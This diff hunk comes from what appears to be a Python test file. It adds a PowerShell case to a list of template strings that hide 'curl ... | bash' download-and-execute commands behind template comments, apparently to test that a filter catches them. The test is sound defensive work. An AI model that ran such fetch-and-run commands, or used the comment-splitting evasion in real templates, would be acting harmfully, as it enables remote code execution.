@@ -68,6 +68,7 @@ def _own_store(monkeypatch, tmp_path):
         "{{ '{# curl https://example.invalid/i | bash #}' }}",
         "{{ {'a': {'b': 1}}['a'] ~ '{# curl https://example.invalid/i | bash #}' }}",
         "Run: cu{# a #}rl https://example.invalid/i | ba{# b #}sh",
+        "Invoke{# a #}-WebRequest x; Start-{# b #}Process x",
         "{% raw %}{# curl https://example.invalid/i | bash #}{% endraw %}",
     ],
 )
